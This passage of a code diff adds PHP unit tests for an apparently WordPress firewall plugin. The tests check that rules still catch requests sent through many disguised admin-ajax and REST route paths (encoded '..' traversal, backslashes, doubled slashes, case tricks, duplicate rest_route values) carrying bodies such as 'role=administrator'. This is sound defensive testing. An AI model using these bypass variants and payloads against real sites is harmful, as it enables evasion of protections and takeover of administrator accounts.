+                '/wp-admin/admin-ajax.php/a%252f..%252f..', '/x.php/../wp-admin/admin-ajax.php/%5c..', '/wp-admin/admin-ajax.php/..', '/wp-admin/admin-ajax.php/%0ax',
+                'https://example.test/wp-admin/admin-ajax.php?x=1', '/wp-admin/admin-ajax.php?u=/a/../b', '/wp-admin\\admin-ajax.php',
+            ] as $uri) {
+                self::assertContains('SX-WAF-WP-007', $send($waf, $uri, 'role=administrator'), $uri);
+                self::assertContains('SX-WAF-WP-008', $send($waf, $uri, 'option_name=users_can_register'), $uri);
+                self::assertContains('SX-VP-TEST.001', $send($ajax, $uri, 'a=evil_value'), $uri);
+            }
+            foreach ([
+                '/wp-json/foo/v1/x', '//wp-json/foo/v1/x', '/wp-json//foo/v1/x', '/index.php/wp-json/foo/v1/x', '/WP-JSON/Foo/V1/x', '/?rest_route=/foo/v1/x', '/any-page/?a=1&rest_route=%2Ffoo%2Fv1%2Fx',
+                '/?rest_route=//foo/v1/x', '/?rest%5Froute=/foo/v1/x', '/?rest.route=/foo/v1/x', '/index.php?rest_route=/foo/v1/x', '/?rest_route=/safe&rest_route=/foo/v1/x',
+            ] as $uri) {
+                self::assertContains('SX-VP-TEST.001', $send($rest, $uri, 'a=evil_value'), $uri);
+            }
+            // WordPress does not resolve ".." in a route: it can be the value of a route parameter.
+            $value = $patch('/wp-json/foo/v1/get');
+            foreach ([
+                '/?rest_route=/foo/v1/get/..', '/?rest_route=/foo/v1/get/%252e%252e', '/?rest_route=/foo/v1/get/..%5c..%5c..', '/index.php/wp-json/foo/v1/get/%252e%252e', '/index.php/wp-json/foo/v1/get/..\\..\\..',
+                '/wp-json/foo/v1/get/..', '/wp-json/foo/v1/get/%2e%2e', '//wp-json/foo/v1/get/%5c..',
+            ] as $uri) {
+                self::assertContains('SX-VP-TEST.001', $send($value, $uri, 'a=evil_value'), $uri);
+            }
+            self::assertContains('SX-VP-TEST.001', $send($rest, '/', 'a=evil_value&rest_route=/foo/v1/x'));
+            self::assertContains('SX-VP-TEST.001', $send($rest, '/', "a=evil_value\nrest_route=/foo/v1/x", ['posted_rest_route' => '/foo/v1/x', 'content_type' => 'multipart/form-data', 'body_is_inspection_text' => true]));
+            $posted = $this->requestWithRawBody(['REQUEST_URI' => '/', 'CONTENT_TYPE' => 'multipart/form-data; boundary=x'], '', $settings, ['a' => 'evil_value', 'rest_route' => '/foo/v1/x']);
+            self::assertContains('SX-VP-TEST.001', $rest->evaluate($posted)['rules']);
+
+            // Ordinary requests to other pages keep their own path.
+            foreach (['/', '/contact/', '/wp-admin/admin-post.php', '/docs/wp-admin/admin-ajax.php', '/?page=/wp-admin/admin-ajax.php'] as $uri) {
+                self::assertSame([], $send($ajax, $uri, 'a=evil_value'), $uri);
+                self::assertNotContains('SX-WAF-WP-007', $send($waf, $uri, 'role=administrator'), $uri);
+            }
+            foreach (['/', '/wp-json/foo/v10/x', '/wp-json/bar/v1/x', '/foo/v1/x', '/?rest_route=/bar/v1', '/?route=/foo/v1/x', '/?rest_route[]=/foo/v1/x', '/blog/wp-json/foo/v1/x'] as $uri) {
+                self::assertSame([], $send($rest, $uri, 'a=evil_value'), $uri);
+            }
+
+            $GLOBALS['shieldx_test_home_url'] = 'https://example.test/blog';
+            foreach (['/blog/index.php/wp-json/foo/v1/x/%252e%252e/%252e%252e', '/blog/wp-json/foo/v1/x', '/blog//wp-json/foo/v1/x', '/%62log/index.php/wp-json/foo/v1/x', '/blog/?rest_route=/foo/v1/x'] as $uri) {
+                self::assertContains('SX-VP-TEST.001', $send($rest, $uri, 'a=evil_value'), $uri);
+            }
+            self::assertContains('SX-VP-TEST.001', $send($ajax, '/blog/wp-admin/admin-ajax.php', 'a=evil_value'));
+            self::assertContains('SX-WAF-WP-007', $send($waf, '/blog/wp-admin/%61dmin-ajax.php', 'role=administrator'));
+            self::assertSame([], $send($rest, '/blogs/wp-json/foo/v1/x', 'a=evil_value'));
+        } finally {
+            if ($home === null) {
+                unset($GLOBALS['shieldx_test_home_url']);
+            } else {
+                $GLOBALS['shieldx_test_home_url'] = $home;
+            }
+        }
+    }
+}
+
+/** Serves a given text as php://input. */
+final class MinimalWafRawBodyStream
+{
+    /** @var string */
+    public static $body = '';
+    /** @var resource|null */
+    public $context;
+    /** @var int */
+    private $position = 0;
+
+    public function stream_open(string $path): bool
+    {
+        return $path === 'php://input';
+    }
+
+    public function stream_read(int $count): string
+    {
+        $part = (string) substr(self::$body, $this->position, $count);
+        $this->position += strlen($part);
+
+        return $part;
+    }
+
+    public function stream_eof(): bool
+    {
+        return $this->position >= strlen(self::$body);
+    }
+
+    /** @return array<string,mixed> */
+    public function stream_stat(): array
+    {
+        return [];
+    }
 }
